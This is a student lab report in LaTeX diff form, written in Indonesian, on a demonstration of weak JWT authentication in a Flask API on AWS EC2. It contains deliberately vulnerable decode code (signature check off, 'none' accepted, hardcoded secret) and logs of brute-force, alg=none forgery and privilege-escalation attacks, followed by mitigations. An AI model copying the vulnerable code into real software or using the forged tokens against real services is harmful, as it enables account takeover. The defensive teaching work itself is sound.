@@ -1,0 +1,705 @@
+\documentclass[11pt,a4paper]{article}
+
+\usepackage[margin=1in]{geometry}
+\usepackage{times}
+\usepackage[utf8]{inputenc}
+\usepackage[T1]{fontenc}
+\usepackage{enumitem}
+\usepackage{url}
+\def\UrlBreaks{\do\/\do\-\do\.}
+\Urlmuskip=0mu plus 2mu
+\usepackage{booktabs}
+\usepackage{array}
+\usepackage{float}
+\usepackage{xcolor}
+\usepackage{upquote}
+\usepackage{listings}
+
+\lstset{
+    basicstyle=\ttfamily\footnotesize,
+    breaklines=true,
+    breakatwhitespace=false,
+    columns=fullflexible,
+    keepspaces=true,
+    frame=single,
+    framerule=0.3pt,
+    rulecolor=\color{black!40},
+    xleftmargin=0pt,
+    aboveskip=0.6em,
+    belowskip=0.4em,
+    showstringspaces=false
+}
+\lstdefinestyle{code}{
+    language=Python,
+    keywordstyle=\bfseries,
+    commentstyle=\itshape\color{black!60}
+}
+\lstdefinestyle{log}{
+    basicstyle=\ttfamily\scriptsize
+}
+
+\title{\textbf{Tugas Akhir Cloud Computing and Cybersecurity} \\ \textbf{Broken Authentication: JWT Lemah pada REST API di AWS EC2} \\ \textbf{Kelompok 7}}
+\author{Khalilullah Al Faath \\ 25/566643/PPA/07139 \\[0.6em] Vicky Mahfudy \\ 25/573019/PPA/07207 \\[0.6em] Alfi Maulana Akbar \\ 25/574622/PPA/07253}
+\date{}
+\setlength{\emergencystretch}{3em}
+
+\begin{document}
+
+\maketitle
+\thispagestyle{empty}
+
+\section*{Ringkasan}
+
+Laporan ini mendokumentasikan demonstrasi Broken Authentication pada REST API yang memakai JSON Web Token (JWT) lemah, dengan dua versi API yang berjalan pada satu instance AWS EC2 di region \texttt{ap-southeast-3} (Jakarta). Versi vulnerable di port 5050 berhasil dieksploitasi oleh tiga serangan (brute-force secret, forgery \texttt{alg=none}, dan privilege escalation). Versi secure di port 5051 menolak ketiga serangan tersebut. Akses jaringan ke instance dibatasi oleh Security Group yang hanya mengizinkan blok IP tim.
+
+\section*{Referensi}
+
+\begin{itemize}[noitemsep]
+    \item OWASP Foundation. \textit{OWASP API Security Top 10, 2023}: API2:2023 Broken Authentication. \url{https://owasp.org/API-Security/editions/2023/en/0xa2-broken-authentication/}
+    \item Jones, M., Bradley, J., Sakimura, N. \textit{JSON Web Token (JWT)}, RFC 7519, IETF, 2015.
+    \item Amazon Web Services. \textit{Amazon EC2 security groups}, dokumentasi AWS.
+    \item Sumber kode dan bukti eksekusi: \url{https://github.com/vickymahfudy/jwt-broken-auth-cloud-security}
+\end{itemize}
+
+\section{Pendahuluan}
+
+\subsection{Latar Belakang}
+
+JWT banyak dipakai sebagai access token pada REST API karena server tidak perlu menyimpan session. Token berisi klaim (misalnya identitas dan role pengguna) yang ditandatangani, sehingga server cukup memverifikasi tanda tangan pada setiap request. Keamanan pendekatan ini bergantung penuh pada cara server menerbitkan dan memverifikasi token. Kesalahan implementasi membuat penyerang dapat memalsukan identitas atau menaikkan hak akses tanpa pernah mengetahui password.
+
+OWASP API Security Top 10 edisi 2023 menempatkan masalah ini pada kategori API2:2023 Broken Authentication. Kategori tersebut mencakup mekanisme autentikasi yang diimplementasikan salah, antara lain menerima token yang tidak ditandatangani atau yang tanda tangannya tidak diverifikasi, memakai secret yang lemah, tidak memvalidasi masa berlaku token, dan tidak membatasi percobaan login berulang.
+
+\subsection{Tujuan}
+
+\begin{itemize}[noitemsep]
+    \item Membangun REST API dengan kelemahan JWT yang sengaja dipasang, lalu men-deploy-nya ke AWS EC2.
+    \item Mengeksploitasi API tersebut melalui jaringan dengan tiga skrip serangan.
+    \item Membangun versi secure dengan mitigasi untuk setiap kelemahan, men-deploy-nya pada instance yang sama, dan membuktikan bahwa ketiga serangan gagal.
+    \item Menjelaskan peran Security Group sebagai lapisan pertahanan di level network.
+\end{itemize}
+
+\subsection{Lingkup}
+
+DVWA tidak memiliki modul JWT atau API, sehingga target pengujian dibangun sendiri dengan Flask (Python) dan PyJWT. Lingkup mencakup tiga endpoint (\texttt{POST /login}, \texttt{GET /profile}, \texttt{GET /admin}), dua pengguna demo (\texttt{alice} dengan role \texttt{user} dan \texttt{admin} dengan role \texttt{admin}), tiga serangan, dan mitigasi pada versi secure. Ketiga serangan dijalankan terhadap instance EC2 melalui internet publik. Aplikasi ini sengaja rentan dan hanya dijalankan untuk keperluan tugas.
+
+\section{Arsitektur dan Desain Sistem}
+
+\subsection{Komponen Cloud}
+
+Kedua versi API berjalan pada satu instance EC2. Tabel~\ref{tab:infra} merangkum konfigurasi infrastruktur yang dipakai.
+
+\begin{table}[H]
+\centering
+\caption{Konfigurasi infrastruktur AWS}
+\label{tab:infra}
+\begin{tabular}{@{}>{\bfseries}p{4cm}p{10.5cm}@{}}
+\toprule
+\textbf{Komponen} & \textbf{Nilai} \\
+\midrule
+Region & \texttt{ap-southeast-3} (Jakarta) \\
+AMI & \texttt{ami-0df5942677c41f8a0} (Amazon Linux 2023 x86\_64 terbaru saat provisioning) \\
+Instance ID & \texttt{i-040d756e80c77abdb} \\
+Instance type & \texttt{t3.micro} \\
+Key pair & \texttt{kel7-jwt-key} \\
+Security Group & \texttt{sg-0e5c3ead97480a864} (\texttt{kel7-jwt-sg}) pada default VPC \texttt{vpc-0117fa92912115203} \\
+Public IP & \texttt{15.232.134.67} \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+Aplikasi dipasang melalui SSH (\texttt{ec2-user}) dengan key pair di atas. Pada instance, Python dan git dipasang dengan \texttt{dnf}, repositori di-clone, lalu dependensi dipasang dalam virtualenv dari \texttt{requirements.txt}. Kedua aplikasi dijalankan di background dengan \texttt{nohup}. Untuk versi secure, \texttt{JWT\_SECRET} dibangkitkan secara acak dengan \texttt{secrets.token\_hex(32)} dan diekspor pada shell yang menjalankan \texttt{app\_secure.py}. Nilai secret tidak disimpan di repositori maupun dokumentasi.
+
+\begin{table}[H]
+\centering
+\caption{Dua versi API pada instance yang sama}
+\label{tab:apis}
+\begin{tabular}{@{}>{\bfseries}p{3.4cm}p{5.4cm}p{5.7cm}@{}}
+\toprule
+\textbf{Aspek} & \textbf{Vulnerable API} & \textbf{Secure API} \\
+\midrule
+Berkas & \texttt{app\_vulnerable.py} & \texttt{app\_secure.py} \\
+Port & 5050 & 5051 \\
+Endpoint & \texttt{/login}, \texttt{/profile}, \texttt{/admin} & Sama, ditambah \texttt{/refresh}, \texttt{/logout} \\
+Secret & Di-hardcode (\texttt{"secret"}) & Dari environment variable \texttt{JWT\_SECRET} \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Security Group}
+
+Security Group \texttt{kel7-jwt-sg} bertindak sebagai firewall stateful pada level instance. Tabel~\ref{tab:sg} menunjukkan aturan ingress yang terpasang (diverifikasi dengan \texttt{describe-security-groups}).
+
+\begin{table}[H]
+\centering
+\caption{Aturan ingress Security Group}
+\label{tab:sg}
+\begin{tabular}{@{}>{\bfseries}p{2.6cm}p{2cm}p{4cm}p{5.4cm}@{}}
+\toprule
+\textbf{Protocol} & \textbf{Port} & \textbf{Source} & \textbf{Fungsi} \\
+\midrule
+TCP & 22 & \texttt{117.20.61.0/24} & Administrasi SSH \\
+TCP & 5050 & \texttt{117.20.61.0/24} & Vulnerable API \\
+TCP & 5051 & \texttt{117.20.61.0/24} & Secure API \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+Sumber akses dibatasi ke blok \texttt{117.20.61.0/24}, yaitu blok /24 yang memuat IP publik tim (\texttt{117.20.61.87}), dan tidak dibuka ke \texttt{0.0.0.0/0}. Alasannya, vulnerable API sengaja dapat diambil alih oleh siapa pun yang mencapainya. Jika port 5050 terbuka ke seluruh internet, instance milik tim menjadi target nyata yang menjalankan aplikasi dengan kelemahan autentikasi dan dapat dipakai pihak lain, misalnya sebagai pijakan awal. Port SSH yang terbuka ke internet juga menjadi sasaran pemindaian dan brute-force otomatis. Dengan source dibatasi, hanya jaringan tim yang dapat berinteraksi dengan kedua API maupun SSH. Blok /24 dipilih dan bukan /32 karena alamat publik pada koneksi ISP dapat berganti dalam blok yang sama, sementara aturan tetap membatasi akses pada blok ISP tersebut.
+
+\subsection{Pembuatan Resource}
+
+Key pair, Security Group, aturan ingress, dan instance dibuat dengan AWS CLI. Potongan berikut menunjukkan aturan ingress untuk port 5050 dan peluncuran instance.
+
+\begin{lstlisting}[style=log]
+aws ec2 authorize-security-group-ingress \
+  --group-id sg-0e5c3ead97480a864 \
+  --protocol tcp --port 5050 --cidr 117.20.61.0/24 \
+  --region ap-southeast-3
+
+aws ec2 run-instances \
+  --image-id ami-0df5942677c41f8a0 \
+  --instance-type t3.micro \
+  --key-name kel7-jwt-key \
+  --security-group-ids sg-0e5c3ead97480a864 \
+  --region ap-southeast-3 \
+  --count 1
+\end{lstlisting}
+
+\section{Implementasi Kerentanan (Vulnerable API)}
+
+\texttt{app\_vulnerable.py} berjalan di port 5050 dan memuat empat kelemahan yang sengaja dipasang.
+
+\subsection{Secret Lemah dan Mudah Ditebak}
+
+Token ditandatangani dengan HS256 memakai secret \texttt{"secret"} yang tertulis di kode. Secret sependek dan seumum ini ada di hampir semua wordlist, sehingga dapat ditemukan lewat brute-force terhadap tanda tangan token yang sah.
+
+\begin{lstlisting}[style=code]
+JWT_SECRET = "secret"
+JWT_ALGORITHM = "HS256"
+\end{lstlisting}
+
+\subsection{Tanda Tangan Tidak Diverifikasi dan alg=none Diterima}
+
+Fungsi \texttt{decode\_token\allowbreak\_insecurely()} memanggil \texttt{jwt.decode()} dengan opsi \texttt{verify\allowbreak\_signature} diset \texttt{False}, dan mengizinkan \texttt{"none"} pada daftar algoritma. Server menerima token apa pun yang payload-nya dapat di-decode, termasuk token tanpa tanda tangan sama sekali.
+
+\begin{lstlisting}[style=code]
+payload = jwt.decode(
+    token,
+    options={"verify_signature": False},
+    algorithms=["HS256", "HS384", "HS512", "none"],
+)
+\end{lstlisting}
+
+\subsection{Token Tidak Pernah Kedaluwarsa}
+
+Payload token yang dibuat pada \texttt{/login} tidak memiliki klaim \texttt{exp}, dan server tidak memeriksa masa berlaku. Token yang bocor tetap berlaku selamanya.
+
+\begin{lstlisting}[style=code]
+payload = {
+    "username": username,
+    "role": user["role"],
+}
+token = jwt.encode(payload, JWT_SECRET, algorithm=JWT_ALGORITHM)
+\end{lstlisting}
+
+\subsection{Klaim role Dipercaya Mentah}
+
+Endpoint \texttt{/admin} hanya memeriksa klaim \texttt{role} di dalam token, tanpa mencocokkannya dengan data pengguna di sisi server. Siapa pun yang dapat mengubah isi token dapat menjadi admin.
+
+\begin{lstlisting}[style=code]
+if payload.get("role") != "admin":
+    return jsonify({"error": "forbidden: admin role required"}), 403
+\end{lstlisting}
+
+\section{Skenario dan Hasil Eksploitasi}
+
+Ketiga skrip serangan dijalankan dari komputer tim terhadap IP publik instance EC2 melalui variabel \texttt{TARGET\_URL}. Seluruh keluaran di bawah ini adalah transcript asli dari eksekusi pada 29 November 2026 (WIB). Baris token yang sangat panjang dipotong ke baris berikutnya agar muat di halaman, isinya tidak diubah.
+
+\begin{lstlisting}[style=log]
+TARGET_URL=http://15.232.134.67:5050 ./venv/bin/python attack_1_bruteforce_secret.py
+TARGET_URL=http://15.232.134.67:5050 ./venv/bin/python attack_2_alg_none_forgery.py
+TARGET_URL=http://15.232.134.67:5050 ./venv/bin/python attack_3_privilege_escalation.py
+\end{lstlisting}
+
+\subsection{Serangan 1: Brute-force Secret JWT}
+
+Skrip \texttt{attack\_1\_bruteforce\_secret.py} login sebagai \texttt{alice} untuk mendapatkan token sah, lalu mencoba memverifikasi tanda tangan token dengan wordlist sepuluh secret umum memakai PyJWT. Secret yang berhasil memverifikasi tanda tangan adalah secret server. Dengan secret tersebut penyerang dapat menandatangani token apa pun. Hasilnya, secret ditemukan pada percobaan keenam.
+
+\begin{lstlisting}[style=log]
+=== Attack 1: Brute-force the JWT secret ===
+
+[*] Step 1: logging in as regular user 'alice' to get a real token
+    POST /login -> status 200
+    body: {"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFsaWNlIiwicm9sZSI6InV
+        zZXIifQ.d2OSEhQTXoXudSiLP-pHMf1xTfig0HD4lfdgZMtkc5c"}
+
+[*] Captured token:
+    eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFsaWNlIiwicm9sZSI6InVzZXIifQ.d2OSEhQT
+        XoXudSiLP-pHMf1xTfig0HD4lfdgZMtkc5c
+
+[*] Step 2: trying common secrets against the token signature
+    tried '123456' -> failed (bad signature)
+    tried 'password' -> failed (bad signature)
+    tried 'admin' -> failed (bad signature)
+    tried 'letmein' -> failed (bad signature)
+    tried 'qwerty' -> failed (bad signature)
+    tried 'secret' -> SUCCESS, signature verified
+
+[+] SUCCESS: real JWT secret found = 'secret'
+[+] Decoded payload with recovered secret: {'username': 'alice', 'role': 'user'}
+\end{lstlisting}
+
+\subsection{Serangan 2: Forgery Token alg=none}
+
+Skrip \texttt{attack\_2\_alg\_none\_forgery.py} membuat token dengan header \texttt{alg} bernilai \texttt{none}, payload untuk \texttt{alice}, dan segmen tanda tangan kosong. Token dikirim ke \texttt{GET /profile} tanpa login. Server menerimanya dengan status 200.
+
+\begin{lstlisting}[style=log]
+=== Attack 2: Forge token with alg 'none' ===
+
+[*] Crafting unsigned token with payload: {'sub': 'alice', 'username': 'alice', 'role': 'user'}
+[*] Forged alg=none token:
+    eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsInVzZXJuYW1lIjoiYWxpY2UiLCJyb2xlIjoi
+        dXNlciJ9.
+
+[*] Sending forged token to GET /profile
+    GET /profile -> status 200
+    body: {"role":"user","username":"alice"}
+
+[+] SUCCESS: server accepted the unsigned alg='none' token.
+\end{lstlisting}
+
+\subsection{Serangan 3: Privilege Escalation lewat Manipulasi role}
+
+Skrip \texttt{attack\_3\_privilege\_escalation.py} lebih dulu memastikan token \texttt{alice} yang sah ditolak di \texttt{/admin} (403). Skrip kemudian membuat token \texttt{alg=none} dengan \texttt{role} diubah menjadi \texttt{admin}. Token palsu itu diterima dan \texttt{alice} masuk ke panel admin.
+
+\begin{lstlisting}[style=log]
+=== Attack 3: Privilege escalation via role tampering ===
+
+[*] Step 1: logging in as regular user 'alice'
+    POST /login -> status 200
+    body: {"token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJ1c2VybmFtZSI6ImFsaWNlIiwicm9sZSI6InV
+        zZXIifQ.d2OSEhQTXoXudSiLP-pHMf1xTfig0HD4lfdgZMtkc5c"}
+
+[*] Step 2: confirming the real user token CANNOT access /admin
+    GET /admin (as alice/user) -> status 403
+    body: {"error":"forbidden: admin role required"}
+
+[*] Step 3: forging a token with role tampered to 'admin'
+    forged payload: {'sub': 'alice', 'username': 'alice', 'role': 'admin'}
+    forged token: eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsInVzZXJuYW1lIjoiYWxpY2
+        UiLCJyb2xlIjoiYWRtaW4ifQ.
+
+[*] Step 4: accessing GET /admin with the forged token
+    GET /admin (forged role=admin) -> status 200
+    body: {"message":"welcome to the admin panel","username":"alice"}
+
+[+] SUCCESS: privilege escalation to admin succeeded.
+\end{lstlisting}
+
+\subsection{Ringkasan Hasil}
+
+\begin{table}[H]
+\centering
+\caption{Hasil serangan terhadap vulnerable API (EC2, port 5050)}
+\label{tab:attack}
+\begin{tabular}{@{}>{\bfseries}p{4.6cm}p{5.4cm}p{4.5cm}@{}}
+\toprule
+\textbf{Serangan} & \textbf{Kelemahan yang dipakai} & \textbf{Hasil} \\
+\midrule
+1. Brute-force secret & Secret lemah & Berhasil, secret \texttt{secret} ditemukan \\
+2. Forgery \texttt{alg=none} & Tanda tangan tidak diverifikasi & Berhasil, \texttt{/profile} status 200 \\
+3. Privilege escalation & \texttt{alg=none} dan klaim \texttt{role} dipercaya & Berhasil, \texttt{/admin} status 200 \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\section{Implementasi Mitigasi (Secure API)}
+
+\texttt{app\_secure.py} berjalan di port 5051 pada instance yang sama dan memiliki endpoint yang sama dengan tambahan \texttt{/refresh} dan \texttt{/logout}. Setiap kelemahan pada Bab 3 mendapat mitigasi.
+
+\subsection{Secret Kuat dari Environment Variable dengan Fail-closed}
+
+Secret dibaca dari \texttt{JWT\_SECRET}. Jika variabel tidak diset, server berhenti saat startup dan tidak jatuh ke secret bawaan. Pada deployment ini nilainya dibangkitkan acak sepanjang 32 byte (64 karakter heksadesimal), sehingga tidak ada di wordlist mana pun.
+
+\begin{lstlisting}[style=code]
+JWT_SECRET = os.environ.get("JWT_SECRET")
+if not JWT_SECRET:
+    if os.environ.get("ALLOW_DEV_SECRET") == "1":
+        JWT_SECRET = secrets.token_urlsafe(48)
+    else:
+        sys.exit("ERROR: JWT_SECRET is not set. ... Refusing to start.")
+\end{lstlisting}
+
+\subsection{Algoritma Dikunci HS256 dan Klaim Wajib}
+
+Pada \texttt{jwt.decode()} daftar algoritma hanya berisi HS256, tanda tangan selalu diverifikasi, dan klaim \texttt{exp}, \texttt{iat}, \texttt{sub}, \texttt{jti} wajib ada. Token \texttt{alg=none} atau token tanpa \texttt{exp} ditolak. Token juga memuat klaim \texttt{type} (\texttt{access} atau \texttt{refresh}) yang dicek agar refresh token tidak dapat dipakai sebagai access token.
+
+\begin{lstlisting}[style=code]
+payload = jwt.decode(
+    token,
+    JWT_SECRET,
+    algorithms=[JWT_ALGORITHM],
+    options={"require": ["exp", "iat", "sub", "jti"]},
+)
+if payload.get("type") != expected_type:
+    return None
+\end{lstlisting}
+
+\subsection{Access Token Singkat dan Refresh Token dengan Rotasi}
+
+Access token berlaku 5 menit dan refresh token 1 jam. Pada \texttt{/refresh}, refresh token yang dipakai langsung dicabut dan sepasang token baru diterbitkan, sehingga refresh token yang dipakai ulang ditolak.
+
+\begin{lstlisting}[style=code]
+ACCESS_TTL = int(os.environ.get("ACCESS_TTL", "300"))
+REFRESH_TTL = int(os.environ.get("REFRESH_TTL", "3600"))
+...
+# Rotation: the used refresh token is revoked, a new pair is issued.
+revoke(payload)
+\end{lstlisting}
+
+\subsection{Role Divalidasi dari User Store Server}
+
+Token hanya membawa identitas pengguna (\texttt{sub}). Role dicari dari user store di server pada setiap request, sehingga mengubah isi token tidak berpengaruh pada hak akses. Password disimpan sebagai hash.
+
+\begin{lstlisting}[style=code]
+username = payload["sub"]
+if USERS[username]["role"] != "admin":
+    return jsonify({"error": "forbidden: admin role required"}), 403
+\end{lstlisting}
+
+\subsection{Rate Limiting pada Login}
+
+Endpoint \texttt{/login} dibatasi sliding window, 10 request per 60 detik untuk setiap alamat IP. Request berlebih dijawab 429 dengan header \texttt{Retry-After}.
+
+\begin{lstlisting}[style=code]
+if rate_limited(request.remote_addr):
+    resp = jsonify({"error": "too many login attempts, try again later"})
+    resp.headers["Retry-After"] = str(LOGIN_WINDOW)
+    return resp, 429
+\end{lstlisting}
+
+\subsection{Pencabutan Token (Revocation)}
+
+Setiap token memiliki \texttt{jti} unik. Endpoint \texttt{/logout} memasukkan \texttt{jti} access token dan refresh token ke denylist di memori, dan \texttt{decode\_token()} menolak token yang \texttt{jti}-nya ada di denylist.
+
+\begin{table}[H]
+\centering
+\caption{Pemetaan kelemahan ke mitigasi}
+\label{tab:map}
+\begin{tabular}{@{}>{\bfseries}p{4.3cm}p{5.3cm}p{4.9cm}@{}}
+\toprule
+\textbf{Kelemahan} & \textbf{Mitigasi} & \textbf{Pemeriksaan} \\
+\midrule
+Secret lemah & \texttt{JWT\_SECRET} acak, fail-closed & Serangan 1 \\
+\texttt{alg=none} diterima & Algoritma dikunci HS256, signature selalu diverifikasi & Serangan 2 dan 3, Extra 1 \\
+Tanpa expiry & \texttt{exp} wajib, access token 5 menit, refresh dengan rotasi & Extra 2, 3, 4 \\
+Role dari token & Role dari user store server & Serangan 3, Extra 1 \\
+Login tanpa batas & Rate limiting 10 per 60 detik per IP & Extra 6 \\
+Token tidak dapat dicabut & Denylist \texttt{jti} pada \texttt{/logout} & Extra 5 \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\section{Hasil Pengujian Ulang (Secure API)}
+
+\subsection{Tiga Serangan terhadap Secure API di EC2}
+
+Skrip serangan yang sama dijalankan terhadap port 5051 pada instance EC2.
+
+\begin{lstlisting}[style=log]
+TARGET_URL=http://15.232.134.67:5051 ./venv/bin/python attack_1_bruteforce_secret.py
+TARGET_URL=http://15.232.134.67:5051 ./venv/bin/python attack_2_alg_none_forgery.py
+TARGET_URL=http://15.232.134.67:5051 ./venv/bin/python attack_3_privilege_escalation.py
+\end{lstlisting}
+
+Pada serangan 1, login berhasil dan menghasilkan access token serta refresh token, tetapi seluruh sepuluh secret pada wordlist gagal memverifikasi tanda tangan.
+
+\begin{lstlisting}[style=log]
+=== Attack 1: Brute-force the JWT secret ===
+
+[*] Step 1: logging in as regular user 'alice' to get a real token
+    POST /login -> status 200
+    body: {"access_token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbGljZSIsInR5cGUiOiJh
+        Y2Nlc3MiLCJqdGkiOiIzZDI4ZDE2ZTkwNmQ0M2E5YmU2OTA2ZTk5ZTIwNzE1YSIsImlhdCI6MTc5NTk1NjI5OCwiZX
+        hwIjoxNzk1OTU2NTk4fQ.yN1IUKMbH85l18jbeVgsB5IhVrkOQbguVseihuKRX_4","expires_in":300,"refres
+        h_token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbGljZSIsInR5cGUiOiJyZWZyZXNoIiw
+        ianRpIjoiNmQ0YTRjOWZlN2Y3NGM1OThlYzBjMTliNzViM2Q4OTEiLCJpYXQiOjE3OTU5NTYyOTgsImV4cCI6MTc5N
+        Tk1OTg5OH0.OCBQ0N17yIueNCpSPAyIURTYzQeqYC18X5GdBwowwvM","token_type":"Bearer"}
+
+[*] Captured token:
+    eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbGljZSIsInR5cGUiOiJhY2Nlc3MiLCJqdGkiOiIzZDI
+        4ZDE2ZTkwNmQ0M2E5YmU2OTA2ZTk5ZTIwNzE1YSIsImlhdCI6MTc5NTk1NjI5OCwiZXhwIjoxNzk1OTU2NTk4fQ.yN
+        1IUKMbH85l18jbeVgsB5IhVrkOQbguVseihuKRX_4
+
+[*] Step 2: trying common secrets against the token signature
+    tried '123456' -> failed (bad signature)
+    tried 'password' -> failed (bad signature)
+    tried 'admin' -> failed (bad signature)
+    tried 'letmein' -> failed (bad signature)
+    tried 'qwerty' -> failed (bad signature)
+    tried 'secret' -> failed (bad signature)
+    tried 'changeme' -> failed (bad signature)
+    tried 'jwtsecret' -> failed (bad signature)
+    tried 'supersecret' -> failed (bad signature)
+    tried 'test' -> failed (bad signature)
+
+[-] FAILED: secret not found in wordlist.
+\end{lstlisting}
+
+Pada serangan 2, token \texttt{alg=none} ditolak dengan status 401.
+
+\begin{lstlisting}[style=log]
+=== Attack 2: Forge token with alg 'none' ===
+
+[*] Crafting unsigned token with payload: {'sub': 'alice', 'username': 'alice', 'role': 'user'}
+[*] Forged alg=none token:
+    eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsInVzZXJuYW1lIjoiYWxpY2UiLCJyb2xlIjoi
+        dXNlciJ9.
+
+[*] Sending forged token to GET /profile
+    GET /profile -> status 401
+    body: {"error":"invalid or expired token"}
+
+[-] FAILED: server rejected the forged token.
+\end{lstlisting}
+
+Pada serangan 3, token \texttt{alice} yang sah tetap mendapat 403 di \texttt{/admin}, dan token palsu dengan \texttt{role=admin} ditolak dengan 401.
+
+\begin{lstlisting}[style=log]
+=== Attack 3: Privilege escalation via role tampering ===
+
+[*] Step 1: logging in as regular user 'alice'
+    POST /login -> status 200
+    body: {"access_token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbGljZSIsInR5cGUiOiJh
+        Y2Nlc3MiLCJqdGkiOiIxYTg4YzA0NDg2MWQ0YjllYmE3NzY5NGIzOGI4ZGY1MyIsImlhdCI6MTc5NTk1NjI5OCwiZX
+        hwIjoxNzk1OTU2NTk4fQ.EnXF_ltka3OJUEmbrjiDEWQwLc_mtxpdChgdxhaePgU","expires_in":300,"refres
+        h_token":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJzdWIiOiJhbGljZSIsInR5cGUiOiJyZWZyZXNoIiw
+        ianRpIjoiMmRjZjliNjVlNWFjNGRjNGIxMzhiY2JkMmNiMmMwYjgiLCJpYXQiOjE3OTU5NTYyOTgsImV4cCI6MTc5N
+        Tk1OTg5OH0.PzCM0jrUSLAiDdn41ENrYwxnZqoU3Kjy02hbAt3aZ3Q","token_type":"Bearer"}
+
+[*] Step 2: confirming the real user token CANNOT access /admin
+    GET /admin (as alice/user) -> status 403
+    body: {"error":"forbidden: admin role required"}
+
+[*] Step 3: forging a token with role tampered to 'admin'
+    forged payload: {'sub': 'alice', 'username': 'alice', 'role': 'admin'}
+    forged token: eyJhbGciOiJub25lIiwidHlwIjoiSldUIn0.eyJzdWIiOiJhbGljZSIsInVzZXJuYW1lIjoiYWxpY2
+        UiLCJyb2xlIjoiYWRtaW4ifQ.
+
+[*] Step 4: accessing GET /admin with the forged token
+    GET /admin (forged role=admin) -> status 401
+    body: {"error":"invalid or expired token"}
+
+[-] FAILED: server rejected the forged admin token.
+\end{lstlisting}
+
+\begin{table}[H]
+\centering
+\caption{Hasil serangan terhadap secure API (EC2, port 5051)}
+\label{tab:defense}
+\begin{tabular}{@{}>{\bfseries}p{4.6cm}p{5.4cm}p{4.5cm}@{}}
+\toprule
+\textbf{Serangan} & \textbf{Respons server} & \textbf{Hasil} \\
+\midrule
+1. Brute-force secret & Tanda tangan tidak cocok untuk seluruh wordlist & Gagal \\
+2. Forgery \texttt{alg=none} & 401 \texttt{invalid or expired token} & Gagal \\
+3. Privilege escalation & 401 \texttt{invalid or expired token} & Gagal \\
+\bottomrule
+\end{tabular}
+\end{table}
+
+\subsection{Pemeriksaan Tambahan (defense\_checks.py)}
+
+\texttt{defense\_checks.py} memverifikasi enam mitigasi tambahan pada \texttt{app\_secure.py}. Skrip ini menjalankan sendiri proses \texttt{app\_secure.py} dengan \texttt{JWT\_SECRET} acak pada port 5061 (pengaturan default) dan 5062 (\texttt{ACCESS\_TTL=2} agar expiry dapat diamati), dan tidak memiliki opsi \texttt{TARGET\_URL}. Karena itu pemeriksaan ini tidak diarahkan ke port 5051 di EC2. Perilaku yang sama pada deployment EC2 sudah terkonfirmasi lewat tiga serangan di atas.
+
+\begin{lstlisting}[style=log]
+--- Extra 1: role tampering with a token re-signed using guessed secret 'secret' (HS256) ---
+    GET /admin (HS256 signed with 'secret', role=admin) -> status 401  body: {"error":"invalid o
+        r expired token"}
+--- Extra 2: token without exp (signed with guessed secret) ---
+    GET /admin (no exp) -> status 401  body: {"error":"invalid or expired token"}
+--- Extra 3: expiry (server started with ACCESS_TTL=2) ---
+    GET /profile immediately -> status 200  body: {"role":"user","username":"alice"}
+    GET /profile after 3s -> status 401  body: {"error":"invalid or expired token"}
+--- Extra 4: refresh token rotation ---
+    POST /refresh -> status 200
+    GET /profile with new access token -> status 200  body: {"role":"user","username":"alice"}
+    POST /refresh again with OLD refresh token (reuse) -> status 401  body: {"error":"invalid or
+         expired refresh token"}
+    GET /profile using refresh token as access token -> status 401  body: {"error":"invalid or e
+        xpired token"}
+--- Extra 5: logout / revocation ---
+    GET /profile before logout -> status 200  body: {"role":"user","username":"alice"}
+    POST /logout -> status 200  body: {"message":"logged out"}
+    GET /profile after logout (same token) -> status 401  body: {"error":"invalid or expired token"}
+    POST /refresh after logout -> status 401  body: {"error":"invalid or expired refresh token"}
+--- Extra 6: login rate limiting (12 wrong-password attempts, limit 10/60s per IP) ---
+    attempt  1: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  2: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  3: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  4: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  5: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  6: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  7: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  8: status 401 {"error":"invalid credentials"}  Retry-After=None
+    attempt  9: status 429 {"error":"too many login attempts, try again later"}  Retry-After=60
+    attempt 10: status 429 {"error":"too many login attempts, try again later"}  Retry-After=60
+    attempt 11: status 429 {"error":"too many login attempts, try again later"}  Retry-After=60
+    attempt 12: status 429 {"error":"too many login attempts, try again later"}  Retry-After=60
+\end{lstlisting}
+
+\begin{table}[H]
+\centering
+\caption{Hasil pemeriksaan tambahan}
+\label{tab:extra}
+\begin{tabular}{@{}>{\bfseries}p{1.6cm}p{6.2cm}p{6.7cm}@{}}
+\toprule
+\textbf{Extra} & \textbf{Pemeriksaan} & \textbf{Hasil} \\
+\midrule
+1 & Token HS256 ditandatangani dengan secret tebakan, \texttt{role=admin} & 401, ditolak \\
+2 & Token tanpa \texttt{exp} & 401, ditolak \\
+3 & Expiry (\texttt{ACCESS\_TTL=2}) & 200 langsung, 401 setelah 3 detik \\
+4 & Rotasi refresh token & Refresh pertama 200, pemakaian ulang 401, refresh token sebagai access token 401 \\
+5 & Logout dan revocation & Access token dan refresh token ditolak (401) setelah logout \\
